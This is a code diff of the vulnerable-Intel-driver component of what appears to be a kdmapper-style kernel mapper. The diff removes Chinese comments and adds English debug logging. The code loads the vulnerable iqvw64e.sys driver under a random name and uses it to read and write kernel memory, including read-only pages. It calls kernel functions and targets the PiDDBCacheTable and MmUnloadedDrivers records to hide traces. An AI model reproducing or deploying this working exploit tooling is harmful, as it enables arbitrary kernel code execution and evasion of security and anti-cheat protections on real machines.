@@ -10,88 +10,57 @@
 #include "nt.hpp"
 #include "portable_executable.hpp"
 
-/**
- * @brief 内存复制缓冲区结构
- * 
- * 用于与漏洞驱动通信的内存复制请求
- */
+extern "C" NTSTATUS NTAPI RtlAdjustPrivilege(ULONG Privilege, BOOLEAN Enable, BOOLEAN CurrentThread, PBOOLEAN OldValue);
+
 typedef struct _COPY_MEMORY_BUFFER_INFO
 {
-	uint64_t case_number;      ///< 情况编号
-	uint64_t reserved;         ///< 保留字段
-	uint64_t source;           ///< 源地址
-	uint64_t destination;      ///< 目标地址
-	uint64_t length;           ///< 复制长度
+	uint64_t case_number;
+	uint64_t reserved;
+	uint64_t source;
+	uint64_t destination;
+	uint64_t length;
 }COPY_MEMORY_BUFFER_INFO, * PCOPY_MEMORY_BUFFER_INFO;
 
-/**
- * @brief 内存填充缓冲区结构
- * 
- * 用于与漏洞驱动通信的内存填充请求
- */
 typedef struct _FILL_MEMORY_BUFFER_INFO
 {
-	uint64_t case_number;      ///< 情况编号
-	uint64_t reserved1;        ///< 保留字段1
-	uint32_t value;            ///< 填充值
-	uint32_t reserved2;        ///< 保留字段2
-	uint64_t destination;      ///< 目标地址
-	uint64_t length;           ///< 填充长度
+	uint64_t case_number;
+	uint64_t reserved1;
+	uint32_t value;
+	uint32_t reserved2;
+	uint64_t destination;
+	uint64_t length;
 }FILL_MEMORY_BUFFER_INFO, * PFILL_MEMORY_BUFFER_INFO;
 
-/**
- * @brief 获取物理地址缓冲区结构
- * 
- * 用于与漏洞驱动通信的地址转换请求
- */
 typedef struct _GET_PHYS_ADDRESS_BUFFER_INFO
 {
-	uint64_t case_number;              ///< 情况编号
-	uint64_t reserved;                ///< 保留字段
-	uint64_t return_physical_address; ///< 返回的物理地址
-	uint64_t address_to_translate;   ///< 要转换的虚拟地址
+	uint64_t case_number;
+	uint64_t reserved;
+	uint64_t return_physical_address;
+	uint64_t address_to_translate;
 }GET_PHYS_ADDRESS_BUFFER_INFO, * PGET_PHYS_ADDRESS_BUFFER_INFO;
 
-/**
- * @brief 映射IO空间缓冲区结构
- * 
- * 用于与漏洞驱动通信的IO空间映射请求
- */
 typedef struct _MAP_IO_SPACE_BUFFER_INFO
 {
-	uint64_t case_number;              ///< 情况编号
-	uint64_t reserved;                ///< 保留字段
-	uint64_t return_value;            ///< 返回值
-	uint64_t return_virtual_address;  ///< 返回的虚拟地址
-	uint64_t physical_address_to_map; ///< 要映射的物理地址
-	uint32_t size;                    ///< 映射大小
+	uint64_t case_number;
+	uint64_t reserved;
+	uint64_t return_value;
+	uint64_t return_virtual_address;
+	uint64_t physical_address_to_map;
+	uint32_t size;
 }MAP_IO_SPACE_BUFFER_INFO, * PMAP_IO_SPACE_BUFFER_INFO;
 
-/**
- * @brief 取消IO空间映射缓冲区结构
- * 
- * 用于与漏洞驱动通信的取消映射请求
- */
 typedef struct _UNMAP_IO_SPACE_BUFFER_INFO
 {
-	uint64_t case_number;      ///< 情况编号
-	uint64_t reserved1;        ///< 保留字段1
-	uint64_t reserved2;        ///< 保留字段2
-	uint64_t virt_address;     ///< 虚拟地址
-	uint64_t reserved3;        ///< 保留字段3
-	uint32_t number_of_bytes;  ///< 字节数
+	uint64_t case_number;
+	uint64_t reserved1;
+	uint64_t reserved2;
+	uint64_t virt_address;
+	uint64_t reserved3;
+	uint32_t number_of_bytes;
 }UNMAP_IO_SPACE_BUFFER_INFO, * PUNMAP_IO_SPACE_BUFFER_INFO;
 
-/// 缓存的驱动名称
 static std::string cachedDriverName = "";
 
-/**
- * @brief 获取随机驱动名称
- * 
- * 生成随机驱动服务名称，用于注册服务
- * 
- * @return std::wstring 驱动名称
- */
 std::wstring intel_driver::GetDriverNameW() {
 	if (cachedDriverName.empty()) {
 		char buffer[100]{};
@@ -108,29 +77,14 @@ std::wstring intel_driver::GetDriverNameW() {
 	return name;
 }
 
-/**
- * @brief 获取驱动文件路径
- * 
- * 获取驱动文件的完整路径(在临时目录中)
- * 
- * @return std::wstring 驱动文件路径
- */
 std::wstring intel_driver::GetDriverPath() {
 	std::wstring temp = utils::GetFullTempPath();
 	if (temp.empty()) {
 		return L"";
 	}
-	return temp + L"\\" + GetDriverNameW();
+	return temp + L"\\" + GetDriverNameW() + L".sys";
 }
 
-/**
- * @brief 检查驱动是否正在运行
- * 
- * 检查漏洞驱动是否已经被加载
- * 
- * @return true 驱动已加载
- * @return false 驱动未加载
- */
 bool intel_driver::IsRunning() {
 	const HANDLE file_handle = CreateFileW(L"\\\\.\\Nal", FILE_ANY_ACCESS, 0, nullptr, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, nullptr);
 	if (file_handle != nullptr && file_handle != INVALID_HANDLE_VALUE)
@@ -141,97 +95,110 @@ bool intel_driver::IsRunning() {
 	return false;
 }
 
-/**
- * @brief 获取调试特权
- * 
- * 启用当前进程的SeDebugPrivilege特权
- * 
- * @return NTSTATUS 操作状态
- */
-NTSTATUS intel_driver::AcquireDebugPrivilege() {
-	HMODULE ntdll = GetModuleHandleA("ntdll.dll");
-	if (ntdll == NULL) {
-		return STATUS_UNSUCCESSFUL;
-	}
-
+LONG intel_driver::AcquireDebugPrivilege() {
 	ULONG SE_DEBUG_PRIVILEGE = 20UL;
 	BOOLEAN SeDebugWasEnabled;
-	NTSTATUS Status = nt::RtlAdjustPrivilege(SE_DEBUG_PRIVILEGE, TRUE, FALSE, &SeDebugWasEnabled);
+	NTSTATUS Status = RtlAdjustPrivilege(SE_DEBUG_PRIVILEGE, TRUE, FALSE, &SeDebugWasEnabled);
 	if (!NT_SUCCESS(Status)) {
-		kdmLog(L"[-] 获取SE_DEBUG_PRIVILEGE失败" << std::endl);
+		kdmLog(L"[-] Failed to acquire SE_DEBUG_PRIVILEGE" << std::endl);
 	}
 	return Status;
 }
 
-/**
- * @brief 加载漏洞驱动
- * 
- * 执行完整的驱动加载流程
- * 
- * @return HANDLE 设备句柄，失败返回INVALID_HANDLE_VALUE
- */
 HANDLE intel_driver::Load() {
 	srand((unsigned)time(NULL) * GetCurrentThreadId());
 
+	std::cout << "[Driver] Step 1: Checking if driver already loaded..." << std::endl;
 	if (intel_driver::IsRunning()) {
-		kdmLog(L"[-] \\Device\\Nal 已被占用。" << std::endl);
-		kdmLog(L"[-] 这意味着已有intel驱动加载或另一个kdmapper实例正在运行" << std::endl);
+		std::cout << "[Driver] WARNING: Device\\Nal is already occupied." << std::endl;
+		std::cout << "[Driver] Driver appears to be already loaded from previous run" << std::endl;
+		std::cout << "[Driver] Attempting to connect to existing driver..." << std::endl;
+		
+		HANDLE hExistingDevice = CreateFileW(L"\\\\.\\Nal", GENERIC_READ | GENERIC_WRITE, 0, nullptr, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+		if (hExistingDevice && hExistingDevice != INVALID_HANDLE_VALUE) {
+			std::cout << "[Driver] SUCCESS: Connected to existing driver!" << std::endl;
+			return hExistingDevice;
+		}
+		std::cout << "[Driver] ERROR: Failed to connect to existing driver" << std::endl;
+		std::cout << "[Driver] Please restart your computer to clear the driver" << std::endl;
 		return INVALID_HANDLE_VALUE;
 	}
+	std::cout << "[Driver] Step 1: OK - Driver not loaded" << std::endl;
 
-	kdmLog(L"[<] 正在加载漏洞驱动，名称: " << GetDriverNameW() << std::endl);
-
+	std::cout << "[Driver] Step 2: Getting driver path..." << std::endl;
 	std::wstring driver_path = GetDriverPath();
 	if (driver_path.empty()) {
-		kdmLog(L"[-] 无法找到临时文件夹" << std::endl);
+		std::cout << "[Driver] ERROR: Can't find temp folder" << std::endl;
 		return INVALID_HANDLE_VALUE;
 	}
+	std::wcout << L"[Driver] Driver path: " << driver_path << std::endl;
 
 	_wremove(driver_path.c_str());
 
+	std::cout << "[Driver] Step 3: Creating driver file from memory..." << std::endl;
 	if (!utils::CreateFileFromMemory(driver_path, reinterpret_cast<const char*>(intel_driver_resource::driver), sizeof(intel_driver_resource::driver))) {
-		kdmLog(L"[-] 创建漏洞驱动文件失败" << std::endl);
+		std::cout << "[Driver] ERROR: Failed to create vulnerable driver file" << std::endl;
+		std::cout << "[Driver] Possible: Anti-virus blocked, or no write permission to temp folder" << std::endl;
 		return INVALID_HANDLE_VALUE;
 	}
+	std::cout << "[Driver] Step 3: OK - Driver file created (" << sizeof(intel_driver_resource::driver) << " bytes)" << std::endl;
+	
+	// Verify the driver file was written correctly
+	DWORD fileAttr = GetFileAttributesW(driver_path.c_str());
+	if (fileAttr == INVALID_FILE_ATTRIBUTES) {
+		std::cout << "[Driver] WARNING: Driver file not found after creation!" << std::endl;
+	} else {
+		HANDLE hFile = CreateFileW(driver_path.c_str(), GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
+		if (hFile != INVALID_HANDLE_VALUE) {
+			DWORD fileSize = GetFileSize(hFile, NULL);
+			CloseHandle(hFile);
+			std::cout << "[Driver] Verified driver file size: " << fileSize << " bytes" << std::endl;
+			if (fileSize != sizeof(intel_driver_resource::driver)) {
+				std::cout << "[Driver] WARNING: File size mismatch! Expected: " << sizeof(intel_driver_resource::driver) << std::endl;
+			}
+		}
+	}
 
+	std::cout << "[Driver] Step 4: Acquiring debug privilege..." << std::endl;
 	auto status = AcquireDebugPrivilege();
 	if (!NT_SUCCESS(status)) {
-		kdmLog(L"[-] 获取SeDebugPrivilege失败" << std::endl);
+		std::cout << "[Driver] ERROR: Failed to acquire SeDebugPrivilege" << std::endl;
 		_wremove(driver_path.c_str());
 		return INVALID_HANDLE_VALUE;
 	}
+	std::cout << "[Driver] Step 4: OK - Debug privilege acquired" << std::endl;
 
+	std::cout << "[Driver] Step 5: Registering and starting driver service..." << std::endl;
 	status = service::RegisterAndStart(driver_path, GetDriverNameW());
 	if (!NT_SUCCESS(status)) {
-		kdmLog(L"[-] 注册并启动漏洞驱动服务失败" << std::endl);
+		std::cout << "[Driver] ERROR: Failed to register and start driver service" << std::endl;
+		std::cout << "[Driver] Possible causes:" << std::endl;
+		std::cout << "[Driver]   - Test Signing Mode NOT enabled (run: bcdedit /set testsigning on)" << std::endl;
+		std::cout << "[Driver]   - Secure Boot enabled (disable in BIOS)" << std::endl;
+		std::cout << "[Driver]   - Driver signature enforcement enabled" << std::endl;
 		_wremove(driver_path.c_str());
 		return INVALID_HANDLE_VALUE;
 	}
+	std::cout << "[Driver] Step 5: OK - Driver service started" << std::endl;
 
+	std::cout << "[Driver] Step 6: Opening device handle..." << std::endl;
 	HANDLE hDevice = CreateFileW(L"\\\\.\\Nal", GENERIC_READ | GENERIC_WRITE, 0, nullptr, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
 
 	if (!hDevice || hDevice == INVALID_HANDLE_VALUE)
 	{
-		kdmLog(L"[-] 加载驱动iqvw64e.sys失败" << std::endl);
+		DWORD err = GetLastError();
+		std::cout << "[Driver] ERROR: Failed to open device handle, error code: " << err << std::endl;
 		service::StopAndRemove(GetDriverNameW());
 		_wremove(driver_path.c_str());
 		return INVALID_HANDLE_VALUE;
 	}
 
+	std::cout << "[Driver] Step 6: OK - Driver loaded successfully!" << std::endl;
 	return hDevice;
 }
 
-/**
- * @brief 卸载漏洞驱动
- * 
- * 执行完整的驱动卸载流程
- * 
- * @param device_handle 设备句柄
- * @return true 卸载成功
- * @return false 卸载失败
- */
 bool intel_driver::Unload(HANDLE device_handle) {
-	kdmLog(L"[<] 正在卸载漏洞驱动" << std::endl);
+	kdmLog(L"[<] Unloading vulnerable driver" << std::endl);
 
 	if (device_handle && device_handle != INVALID_HANDLE_VALUE) {
 		CloseHandle(device_handle);
@@ -239,7 +206,7 @@ bool intel_driver::Unload(HANDLE device_handle) {
 
 	auto status = service::StopAndRemove(GetDriverNameW());
 	if (!NT_SUCCESS(status)) {
-		kdmLog(L"[-] 停止并移除服务失败" << std::endl);
+		kdmLog(L"[-] Failed to stop and remove service" << std::endl);
 	}
 
 	std::wstring driver_path = GetDriverPath();
@@ -254,7 +221,7 @@ bool intel_driver::Unload(HANDLE device_handle) {
 		file_ofstream.write((char*)randomData, newFileLen);
 		file_ofstream.close();
 		delete[] randomData;
-		kdmLog(L"[+] 漏洞驱动数据已销毁" << std::endl);
+		kdmLog(L"[+] Vulnerable driver data destroyed" << std::endl);
 	}
 
 	_wremove(driver_path.c_str());
@@ -262,11 +229,6 @@ bool intel_driver::Unload(HANDLE device_handle) {
 	return true;
 }
 
-/**
- * @brief 内核内存复制
- * 
- * 在内核内存空间中复制数据
- */
 bool intel_driver::MemCopy(HANDLE device_handle, uint64_t destination, uint64_t source, uint64_t size) {
 	if (!destination || !source || !size)
 		return false;
@@ -282,11 +244,6 @@ bool intel_driver::MemCopy(HANDLE device_handle, uint64_t destination, uint64_t 
 	return DeviceIoControl(device_handle, ioctl1, &copy_memory_buffer, sizeof(copy_memory_buffer), nullptr, 0, &bytes_returned, nullptr);
 }
 
-/**
- * @brief 内核内存填充
- * 
- * 用指定值填充内核内存区域
- */
 bool intel_driver::SetMemory(HANDLE device_handle, uint64_t address, uint32_t value, uint64_t size) {
 	if (!address || !size)
 		return false;
@@ -302,11 +259,6 @@ bool intel_driver::SetMemory(HANDLE device_handle, uint64_t address, uint32_t va
 	return DeviceIoControl(device_handle, ioctl1, &fill_memory_buffer, sizeof(fill_memory_buffer), nullptr, 0, &bytes_returned, nullptr);
 }
 
-/**
- * @brief 获取物理地址
- * 
- * 将虚拟地址转换为物理地址
- */
 bool intel_driver::GetPhysicalAddress(HANDLE device_handle, uint64_t address, uint64_t* out_physical_address) {
 	if (!address)
 		return false;
@@ -325,11 +277,6 @@ bool intel_driver::GetPhysicalAddress(HANDLE device_handle, uint64_t address, ui
 	return true;
 }
 
-/**
- * @brief 映射IO空间
- * 
- * 将物理内存映射到虚拟地址空间
- */
 uint64_t intel_driver::MapIoSpace(HANDLE device_handle, uint64_t physical_address, uint32_t size) {
 	if (!physical_address || !size)
 		return 0;
@@ -348,11 +295,6 @@ uint64_t intel_driver::MapIoSpace(HANDLE device_handle, uint64_t physical_addres
 	return map_io_space_buffer.return_virtual_address;
 }
 
-/**
- * @brief 取消IO空间映射
- * 
- * 取消之前的IO空间映射
- */
 bool intel_driver::UnmapIoSpace(HANDLE device_handle, uint64_t address, uint32_t size) {
 	if (!address || !size)
 		return false;
@@ -368,29 +310,14 @@ bool intel_driver::UnmapIoSpace(HANDLE device_handle, uint64_t address, uint32_t
 	return DeviceIoControl(device_handle, ioctl1, &unmap_io_space_buffer, sizeof(unmap_io_space_buffer), nullptr, 0, &bytes_returned, nullptr);
 }
 
-/**
- * @brief 读取内核内存
- * 
- * 从内核地址空间读取数据到用户缓冲区
- */
 bool intel_driver::ReadMemory(HANDLE device_handle, uint64_t address, void* buffer, uint64_t size) {
 	return MemCopy(device_handle, reinterpret_cast<uint64_t>(buffer), address, size);
 }
 
-/**
- * @brief 写入内核内存
- * 
- * 将用户缓冲区数据写入内核地址空间
- */
 bool intel_driver::WriteMemory(HANDLE device_handle, uint64_t address, void* buffer, uint64_t size) {
 	return MemCopy(device_handle, address, reinterpret_cast<uint64_t>(buffer), size);
 }
 
-/**
- * @brief 写入只读内存
- * 
- * 绕过写保护向只读内核内存写入数据
- */
 bool intel_driver::WriteToReadOnlyMemory(HANDLE device_handle, uint64_t address, void* buffer, uint32_t size) {
 	if (!address || !buffer || !size)
 		return false;
@@ -398,14 +325,14 @@ bool intel_driver::WriteToReadOnlyMemory(HANDLE device_handle, uint64_t address,
 	uint64_t physical_address = 0;
 
 	if (!GetPhysicalAddress(device_handle, address, &physical_address)) {
-		kdmLog(L"[-] 转换虚拟地址失败 0x" << reinterpret_cast<void*>(address) << std::endl);
+		kdmLog(L"[-] Failed to translate virtual address 0x" << reinterpret_cast<void*>(address) << std::endl);
 		return false;
 	}
 
 	const uint64_t mapped_physical_memory = MapIoSpace(device_handle, physical_address, size);
 
 	if (!mapped_physical_memory) {
-		kdmLog(L"[-] 映射IO空间失败 0x" << reinterpret_cast<void*>(physical_address) << std::endl);
+		kdmLog(L"[-] Failed to map IO space 0x" << reinterpret_cast<void*>(physical_address) << std::endl);
 		return false;
 	}
 
@@ -416,11 +343,6 @@ bool intel_driver::WriteToReadOnlyMemory(HANDLE device_handle, uint64_t address,
 	return result;
 }
 
-/**
- * @brief 分配内核内存池
- * 
- * 从内核池分配内存
- */
 uint64_t intel_driver::AllocatePool(HANDLE device_handle, nt::POOL_TYPE pool_type, uint64_t size) {
 	if (!size)
 		return 0;
@@ -428,7 +350,7 @@ uint64_t intel_driver::AllocatePool(HANDLE device_handle, nt::POOL_TYPE pool_typ
 	uint64_t kernel_ExAllocatePool = GetKernelModuleExport(device_handle, utils::GetKernelModuleAddress("ntoskrnl.exe"), "ExAllocatePoolWithTag");
 
 	if (!kernel_ExAllocatePool) {
-		kdmLog(L"[!] 查找ExAllocatePoolWithTag失败" << std::endl);
+		kdmLog(L"[!] Failed to find ExAllocatePoolWithTag" << std::endl);
 		return 0;
 	}
 
@@ -440,11 +362,6 @@ uint64_t intel_driver::AllocatePool(HANDLE device_handle, nt::POOL_TYPE pool_typ
 	return allocated_pool;
 }
 
-/**
- * @brief 释放内核内存池
- * 
- * 释放之前分配的内核内存
- */
 bool intel_driver::FreePool(HANDLE device_handle, uint64_t address) {
 	if (!address)
 		return false;
@@ -452,18 +369,13 @@ bool intel_driver::FreePool(HANDLE device_handle, uint64_t address) {
 	uint64_t kernel_ExFreePool = GetKernelModuleExport(device_handle, utils::GetKernelModuleAddress("ntoskrnl.exe"), "ExFreePool");
 
 	if (!kernel_ExFreePool) {
-		kdmLog(L"[!] 查找ExFreePool失败" << std::endl);
+		kdmLog(L"[!] Failed to find ExFreePool" << std::endl);
 		return false;
 	}
 
 	return CallKernelFunction<void>(device_handle, nullptr, kernel_ExFreePool, address);
 }
 
-/**
- * @brief 获取内核模块导出函数地址
- * 
- * 解析内核模块的导出表获取函数地址
- */
 uint64_t intel_driver::GetKernelModuleExport(HANDLE device_handle, uint64_t kernel_module_base, const std::string& function_name) {
 	if (!kernel_module_base)
 		return 0;
@@ -520,11 +432,34 @@ uint64_t intel_driver::GetKernelModuleExport(HANDLE device_handle, uint64_t kern
 	return 0;
 }
 
-/**
- * @brief 解析相对地址
- * 
- * 从指令中解析RIP相对地址
- */
+PVOID intel_driver::ResolveRelativeAddress(HANDLE device_handle, _In_ PVOID Instruction, _In_ ULONG OffsetOffset, _In_ ULONG InstructionSize) {
+	std::cout << "[ResolveRelativeAddress] Instruction=0x" << std::hex << (uintptr_t)Instruction << std::dec << std::endl;
+	std::cout << "[ResolveRelativeAddress] OffsetOffset=" << OffsetOffset << ", InstructionSize=" << InstructionSize << std::endl;
+	std::cout.flush();
+	
+	ULONG_PTR Instr = (ULONG_PTR)Instruction;
+	LONG RipOffset = 0;
+	
+	ULONG_PTR readAddr = Instr + OffsetOffset;
+	std::cout << "[ResolveRelativeAddress] Reading offset from kernel 0x" << std::hex << readAddr << std::dec << std::endl;
+	std::cout.flush();
+	
+	if (!ReadMemory(device_handle, readAddr, &RipOffset, sizeof(LONG))) {
+		std::cout << "[ResolveRelativeAddress] Failed to read from kernel memory!" << std::endl;
+		return nullptr;
+	}
+	
+	std::cout << "[ResolveRelativeAddress] RipOffset=" << RipOffset << std::endl;
+	std::cout.flush();
+	
+	PVOID ResolvedAddr = (PVOID)(Instr + InstructionSize + RipOffset);
+	
+	std::cout << "[ResolveRelativeAddress] ResolvedAddr=0x" << std::hex << (uintptr_t)ResolvedAddr << std::dec << std::endl;
+	std::cout.flush();
+	
+	return ResolvedAddr;
+}
+
 PVOID intel_driver::ResolveRelativeAddress(_In_ PVOID Instruction, _In_ ULONG OffsetOffset, _In_ ULONG InstructionSize) {
 	ULONG_PTR Instr = (ULONG_PTR)Instruction;
 	LONG RipOffset = 0;
@@ -533,31 +468,31 @@ PVOID intel_driver::ResolveRelativeAddress(_In_ PVOID Instruction, _In_ ULONG Of
 	return ResolvedAddr;
 }
 
-/**
- * @brief 独占获取资源锁
- * 
- * 调用内核的ExAcquireResourceExclusiveLite函数
- */
 bool intel_driver::ExAcquireResourceExclusiveLite(HANDLE device_handle, PVOID Resource, BOOLEAN wait) {
 	if (!Resource)
 		return false;
 
+	std::cout << "[ExAcquireResourceExclusiveLite] Getting kernel export..." << std::endl;
+	std::cout.flush();
+	
 	uint64_t kernel_ExAcquireResourceExclusiveLite = GetKernelModuleExport(device_handle, utils::GetKernelModuleAddress("ntoskrnl.exe"), "ExAcquireResourceExclusiveLite");
 
 	if (!kernel_ExAcquireResourceExclusiveLite) {
-		kdmLog(L"[!] 查找ExAcquireResourceExclusiveLite失败" << std::endl);
+		std::cout << "[ExAcquireResourceExclusiveLite] Failed to find export" << std::endl;
 		return false;
 	}
+	
+	std::cout << "[ExAcquireResourceExclusiveLite] Export found at: 0x" << std::hex << kernel_ExAcquireResourceExclusiveLite << std::dec << std::endl;
+	std::cout << "[ExAcquireResourceExclusiveLite] Calling kernel function..." << std::endl;
+	std::cout.flush();
 
 	BOOLEAN out;
-	return (CallKernelFunction(device_handle, &out, kernel_ExAcquireResourceExclusiveLite, Resource, wait) && out);
+	bool result = (CallKernelFunction(device_handle, &out, kernel_ExAcquireResourceExclusiveLite, Resource, wait) && out);
+	
+	std::cout << "[ExAcquireResourceExclusiveLite] Result: " << (result ? "SUCCESS" : "FAILED") << std::endl;
+	return result;
 }
 
-/**
- * @brief 释放资源锁
- * 
- * 调用内核的ExReleaseResourceLite函数
- */
 bool intel_driver::ExReleaseResourceLite(HANDLE device_handle, PVOID Resource) {
 	if (!Resource)
 		return false;
@@ -565,18 +500,13 @@ bool intel_driver::ExReleaseResourceLite(HANDLE device_handle, PVOID Resource) {
 	uint64_t kernel_ExReleaseResourceLite = GetKernelModuleExport(device_handle, utils::GetKernelModuleAddress("ntoskrnl.exe"), "ExReleaseResourceLite");
 
 	if (!kernel_ExReleaseResourceLite) {
-		kdmLog(L"[!] 查找ExReleaseResourceLite失败" << std::endl);
+		kdmLog(L"[!] Failed to find ExReleaseResourceLite" << std::endl);
 		return false;
 	}
 
 	return CallKernelFunction<void>(device_handle, nullptr, kernel_ExReleaseResourceLite, Resource);
 }
 
-/**
- * @brief 从AVL表中删除元素
- * 
- * 调用内核的RtlDeleteElementGenericTableAvl函数
- */
 BOOLEAN intel_driver::RtlDeleteElementGenericTableAvl(HANDLE device_handle, PVOID Table, PVOID Buffer) {
 	if (!Table)
 		return false;
@@ -584,7 +514,7 @@ BOOLEAN intel_driver::RtlDeleteElementGenericTableAvl(HANDLE device_handle, PVOI
 	uint64_t kernel_RtlDeleteElementGenericTableAvl = GetKernelModuleExport(device_handle, utils::GetKernelModuleAddress("ntoskrnl.exe"), "RtlDeleteElementGenericTableAvl");
 
 	if (!kernel_RtlDeleteElementGenericTableAvl) {
-		kdmLog(L"[!] 查找RtlDeleteElementGenericTableAvl失败" << std::endl);
+		kdmLog(L"[!] Failed to find RtlDeleteElementGenericTableAvl" << std::endl);
 		return false;
 	}
 
@@ -592,11 +522,6 @@ BOOLEAN intel_driver::RtlDeleteElementGenericTableAvl(HANDLE device_handle, PVOI
 	return (CallKernelFunction(device_handle, &out, kernel_RtlDeleteElementGenericTableAvl, Table, Buffer) && out);
 }
 
-/**
- * @brief 在AVL表中查找元素
- * 
- * 调用内核的RtlLookupElementGenericTableAvl函数
- */
 PVOID intel_driver::RtlLookupElementGenericTableAvl(HANDLE device_handle, nt::PRTL_AVL_TABLE Table, PVOID Buffer) {
 	if (!Table)
 		return nullptr;
@@ -604,7 +529,7 @@ PVOID intel_driver::RtlLookupElementGenericTableAvl(HANDLE device_handle, nt::PR
 	uint64_t kernel_RtlLookupElementGenericTableAvl = GetKernelModuleExport(device_handle, utils::GetKernelModuleAddress("ntoskrnl.exe"), "RtlLookupElementGenericTableAvl");
 
 	if (!kernel_RtlLookupElementGenericTableAvl) {
-		kdmLog(L"[!] 查找RtlLookupElementGenericTableAvl失败" << std::endl);
+		kdmLog(L"[!] Failed to find RtlLookupElementGenericTableAvl" << std::endl);
 		return nullptr;
 	}
 
@@ -615,11 +540,6 @@ PVOID intel_driver::RtlLookupElementGenericTableAvl(HANDLE device_handle, nt::PR
 	return out;
 }
 
-/**
- * @brief 在PiDDB缓存表中查找条目
- * 
- * 根据时间戳和驱动名在PiDDBCacheTable中查找条目
- */
 nt::PiDDBCacheEntry* intel_driver::LookupEntry(HANDLE device_handle, nt::PRTL_AVL_TABLE PiDDBCacheTable, ULONG timestamp, const wchar_t* name) {
 	nt::PiDDBCacheEntry localentry{};
 	localentry.TimeDateStamp = timestamp;
@@ -630,54 +550,52 @@ nt::PiDDBCacheEntry* intel_driver::LookupEntry(HANDLE device_handle, nt::PRTL_AV
 	return (nt::PiDDBCacheEntry*)RtlLookupElementGenericTableAvl(device_handle, PiDDBCacheTable, (PVOID)&localentry);
 }
 
-/**
- * @brief 在内核中搜索特征码
- * 
- * 在指定内核内存范围内搜索特征码模式
- */
 uintptr_t intel_driver::FindPatternAtKernel(HANDLE device_handle, uintptr_t dwAddress, uintptr_t dwLen, BYTE* bMask, const char* szMask) {
 	if (!dwAddress) {
-		kdmLog(L"[-] 无模块地址用于特征码搜索" << std::endl);
+		kdmLog(L"[-] No module address for pattern search" << std::endl);
 		return 0;
 	}
 
 	if (dwLen > 1024 * 1024 * 1024) {
-		kdmLog(L"[-] 无法搜索特征码，节区过大" << std::endl);
+		kdmLog(L"[-] Can't search pattern, section too large" << std::endl);
 		return 0;
 	}
 
+	std::cout << "[FindPatternAtKernel] Reading " << dwLen << " bytes from 0x" << std::hex << dwAddress << std::dec << std::endl;
+	std::cout.flush();
+
 	auto sectionData = std::make_unique<BYTE[]>(dwLen);
 	if (!ReadMemory(device_handle, dwAddress, sectionData.get(), dwLen)) {
-		kdmLog(L"[-] FindPatternAtKernel读取失败" << std::endl);
+		kdmLog(L"[-] FindPatternAtKernel read failed" << std::endl);
 		return 0;
 	}
+
+	std::cout << "[FindPatternAtKernel] Read complete, searching pattern..." << std::endl;
+	std::cout.flush();
 
 	auto result = utils::FindPattern((uintptr_t)sectionData.get(), dwLen, bMask, szMask);
 
 	if (result <= 0) {
+		std::cout << "[FindPatternAtKernel] Pattern not found" << std::endl;
 		return 0;
 	}
 	result = dwAddress - (uintptr_t)sectionData.get() + result;
+	std::cout << "[FindPatternAtKernel] Pattern found at: 0x" << std::hex << result << std::dec << std::endl;
 	return result;
 }
 
-/**
- * @brief 在内核中查找节区
- * 
- * 在内核模块中查找指定名称的节区
- */
 uintptr_t intel_driver::FindSectionAtKernel(HANDLE device_handle, const char* sectionName, uintptr_t modulePtr, PULONG size) {
 	if (!modulePtr)
 		return 0;
 	BYTE headers[0x1000];
 	if (!ReadMemory(device_handle, modulePtr, headers, 0x1000)) {
-		kdmLog(L"[-] 无法读取模块头" << std::endl);
+		kdmLog(L"[-] Failed to read module headers" << std::endl);
 		return 0;
 	}
 	ULONG sectionSize = 0;
 	uintptr_t section = (uintptr_t)utils::FindSection(sectionName, (uintptr_t)headers, &sectionSize);
 	if (!section || !sectionSize) {
-		kdmLog(L"[-] 无法找到节区" << std::endl);
+		kdmLog(L"[-] Failed to find section" << std::endl);
 		return 0;
 	}
 	if (size)
@@ -685,27 +603,23 @@ uintptr_t intel_driver::FindSectionAtKernel(HANDLE device_handle, const char* se
 	return section - (uintptr_t)headers + modulePtr;
 }
 
-/**
- * @brief 在内核节区中搜索特征码
- * 
- * 在指定内核模块节区中搜索特征码模式
- */
 uintptr_t intel_driver::FindPatternInSectionAtKernel(HANDLE device_handle, const char* sectionName, uintptr_t modulePtr, BYTE* bMask, const char* szMask) {
 	ULONG sectionSize = 0;
 	uintptr_t section = FindSectionAtKernel(device_handle, sectionName, modulePtr, &sectionSize);
 	return FindPatternAtKernel(device_handle, section, sectionSize, bMask, szMask);
 }
 
-/**
- * @brief 清理已卸载驱动列表
- * 
- * 从内核的MmUnloadedDrivers中删除驱动记录
- */
 bool intel_driver::ClearMmUnloadedDrivers(HANDLE device_handle) {
 	ULONG buffer_size = 0;
 	void* buffer = nullptr;
 
-	NTSTATUS status = NtQuerySystemInformation(static_cast<SYSTEM_INFORMATION_CLASS>(nt::SystemExtendedHandleInformation), buffer, buffer_size, &buffer_size);
+	static auto pNtQuerySystemInformation = (NTSTATUS(NTAPI*)(ULONG, PVOID, ULONG, PULONG))
+		GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtQuerySystemInformation");
+
+	if (!pNtQuerySystemInformation)
+		return false;
+
+	NTSTATUS status = pNtQuerySystemInformation(static_cast<ULONG>(nt::SystemExtendedHandleInformation), buffer, buffer_size, &buffer_size);
 
 	while (status == STATUS_INFO_LENGTH_MISMATCH)
 	{
@@ -713,7 +627,7 @@ bool intel_driver::ClearMmUnloadedDrivers(HANDLE device_handle) {
 			VirtualFree(buffer, 0, MEM_RELEASE);
 
 		buffer = VirtualAlloc(nullptr, buffer_size, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
-		status = NtQuerySystemInformation(static_cast<SYSTEM_INFORMATION_CLASS>(nt::SystemExtendedHandleInformation), buffer, buffer_size, &buffer_size);
+		status = pNtQuerySystemInformation(static_cast<ULONG>(nt::SystemExtendedHandleInformation), buffer, buffer_size, &buffer_size);
 	}
 
 	if (!NT_SUCCESS(status) || buffer == nullptr)
@@ -731,10 +645,10 @@ bool intel_driver::ClearMmUnloadedDrivers(HANDLE device_handle) {
 	{
 		const nt::SYSTEM_HANDLE current_system_handle = system_handle_inforamtion->Handles[i];
 
-		if (current_system_handle.UniqueProcessId != reinterpret_cast<HANDLE>(static_cast<uint64_t>(GetCurrentProcessId())))
+		if (current_system_handle.UniqueProcessId != (HANDLE)(DWORD_PTR)GetCurrentProcessId())
